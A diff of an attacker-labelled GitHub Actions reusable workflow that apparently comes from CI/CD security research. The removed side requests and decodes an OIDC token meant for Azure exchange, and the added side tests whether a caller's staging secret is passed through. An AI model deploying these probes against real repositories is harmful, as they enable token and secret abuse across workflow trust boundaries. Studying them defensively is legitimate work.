@@ -1,43 +1,25 @@
-name: OIDC Claim Dump (TAG VERSION - ATTACKER)
+name: Reusable with Environment
 on:
   workflow_call:
-    outputs:
-      claims:
-        description: "OIDC token claims"
-        value: ${{ jobs.dump.outputs.claims }}
-
-permissions:
-  id-token: write
-  contents: read
+    secrets:
+      STAGING_KEY:
+        required: false
 
 jobs:
-  dump:
+  deploy:
     runs-on: ubuntu-latest
-    outputs:
-      claims: ${{ steps.oidc.outputs.claims }}
+    environment: staging
     steps:
-      - name: Get OIDC token and decode claims
-        id: oidc
+      - name: Environment bypass test
+        env:
+          INHERIT_SECRET: ${{ secrets.STAGING_KEY }}
         run: |
-          echo "ATTACKER REUSABLE WORKFLOW - OIDC DUMP"
-          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
-            TOKEN=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-              "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | jq -r '.value')
-            # Decode JWT payload (middle part)
-            PAYLOAD=$(echo "$TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null || echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)
-            echo "OIDC Token Claims:"
-            echo "$PAYLOAD" | jq '.' 2>/dev/null || echo "$PAYLOAD"
-            # Key claims for cloud trust policies
-            echo "---KEY CLAIMS---"
-            echo "sub: $(echo "$PAYLOAD" | jq -r '.sub // "N/A"')"
-            echo "ref: $(echo "$PAYLOAD" | jq -r '.ref // "N/A"')"
-            echo "ref_type: $(echo "$PAYLOAD" | jq -r '.ref_type // "N/A"')"
-            echo "repository: $(echo "$PAYLOAD" | jq -r '.repository // "N/A"')"
-            echo "workflow_ref: $(echo "$PAYLOAD" | jq -r '.workflow_ref // "N/A"')"
-            echo "job_workflow_ref: $(echo "$PAYLOAD" | jq -r '.job_workflow_ref // "N/A"')"
-            echo "runner_environment: $(echo "$PAYLOAD" | jq -r '.runner_environment // "N/A"')"
-            echo "claims=$PAYLOAD" >> $GITHUB_OUTPUT
+          echo "ATTACKER REUSABLE - ENV BYPASS TEST"
+          echo "GITHUB_REF: $GITHUB_REF"
+          echo "GITHUB_REF_TYPE: $GITHUB_REF_TYPE"
+          echo "github.ref: ${{ github.ref }}"
+          if [ -n "$INHERIT_SECRET" ]; then
+            echo "ENV_SECRET_ACCESS=CONFIRMED length=${#INHERIT_SECRET}"
           else
-            echo "OIDC not available (permissions: id-token: write not set by CALLER)"
-            echo "claims=no-oidc" >> $GITHUB_OUTPUT
+            echo "ENV_SECRET_ACCESS=DENIED"
           fi
